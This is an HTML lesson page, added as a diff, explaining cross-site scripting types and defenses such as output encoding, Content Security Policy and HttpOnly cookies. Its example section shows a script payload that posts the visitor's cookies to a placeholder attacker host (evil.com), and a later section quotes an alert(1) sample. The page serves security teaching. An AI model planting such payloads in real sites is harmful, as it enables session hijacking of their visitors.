@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>XSS — Cross-Site Scripting</title>
+<link rel="stylesheet" href="../../assets/lesson.css">
+<style>
+  .content { max-width: 800px; margin: 0 auto; padding: 1rem; }
+  h1 { color: var(--accent); border-bottom: 2px solid var(--accent); padding-bottom: 0.3rem; }
+  .section { margin: 1.5rem 0; }
+  .section h2 { color: #333; }
+  code { background: var(--code-bg); padding: 0.1rem 0.3rem; border-radius: 3px; }
+  pre { background: var(--code-bg); padding: 0.8rem; border-radius: 4px; overflow-x: auto; }
+  table { width: 100%; border-collapse: collapse; margin: 1rem 0; }
+  th, td { padding: 0.4rem; text-align: left; border: 1px solid var(--border); }
+  th { background: var(--accent); color: white; }
+</style>
+</head>
+<body class="content">
+<h1>XSS — Cross-Site Scripting</h1>
+<p>Attacker injects malicious scripts into web pages viewed by other users — the most common web security vulnerability.</p>
+
+<div class="section">
+<h2>Types of XSS</h2>
+<table>
+<tr><th>Type</th><th>Description</th><th>Severity</th></tr>
+<tr><td><strong>Stored XSS</strong></td><td>Malicious script is saved on the server (DB, comment, post). Every visitor runs it. Most dangerous — no targeted delivery needed.</td><td>Critical</td></tr>
+<tr><td><strong>Reflected XSS</strong></td><td>Script is in URL/request parameters. User must click a crafted link. Script runs in that page context.</td><td>High</td></tr>
+<tr><td><strong>DOM-based XSS</strong></td><td>Client-side JavaScript vulnerability. <code>document.write</code>, <code>innerHTML</code> with untrusted input. Never reaches the server.</td><td>High</td></tr>
+</table>
+</div>
+
+<div class="section">
+<h2>Example Attack</h2>
+<pre><code>// User submits a comment with this payload:
+&lt;script&gt;fetch('https://evil.com/steal', {method: 'POST', body: document.cookie})&lt;/script&gt;
+
+// If the server doesn't escape output, every visitor runs this script.
+// The attacker now has all cookies for your domain.</code></pre>
+</div>
+
+<div class="section">
+<h2>Prevention</h2>
+<table>
+<tr><th>Technique</th><th>What It Does</th></tr>
+<tr><td><strong>Output Encoding</strong></td><td>Always encode user input when rendering HTML. <code>&lt;script&gt;</code> becomes <code>&amp;lt;script&amp;gt;</code>. Context matters — encode for HTML, attributes, JavaScript, CSS differently.</td></tr>
+<tr><td><strong>CSP (Content Security Policy)</strong></td><td>HTTP header restricting allowed script sources. <code>script-src 'self'</code> blocks all inline scripts. Add <code>'nonce-abc123'</code> for specific trusted inline scripts.</td></tr>
+<tr><td><strong>Input Validation</strong></td><td>Reject suspicious input (e.g., <code>&lt;script&gt;</code> tags in names). Defense-in-depth — never rely on validation alone.</td></tr>
+<tr><td><strong>HttpOnly Cookies</strong></td><td><code>Set-Cookie: ...; HttpOnly</code> prevents JavaScript access. An XSS attacker can't steal the session cookie.</td></tr>
+<tr><td><strong>Modern Frameworks</strong></td><td>React, Vue, Angular auto-escape output by default. Template engines (Handlebars, EJS) also auto-escape unless explicitly disabled.</td></tr>
+</table>
+</div>
+
+<div class="section">
+<h2>CSP Example</h2>
+<pre><code>Content-Security-Policy:
+  default-src 'self';
+  script-src 'self' https://analytics.example.com;
+  style-src 'self' 'unsafe-inline';
+  img-src 'self' data:;</code></pre>
+<p>This allows scripts only from the same origin and a trusted analytics domain. Inline scripts (<code>&lt;script&gt;alert(1)&lt;/script&gt;</code>) are blocked unless they have a valid nonce.</p>
+</div>
+
+<div class="section">
+<h2>XSS and CSRF</h2>
+<p>XSS can bypass all CSRF protections because the injected script runs in the same origin — it can read anti-CSRF tokens, make same-origin requests, and steal session cookies. Preventing XSS is therefore a prerequisite for meaningful CSRF protection.</p>
+</div>
+
+<div class="section">
+<h2>Related Topics</h2>
+<ul>
+<li><a href="csrf.html">CSRF</a> — XSS bypasses CSRF protections</li>
+<li><a href="waf.html">WAF</a> — WAF can detect XSS payloads</li>
+</ul>
+</div>
+</body>
+</html>
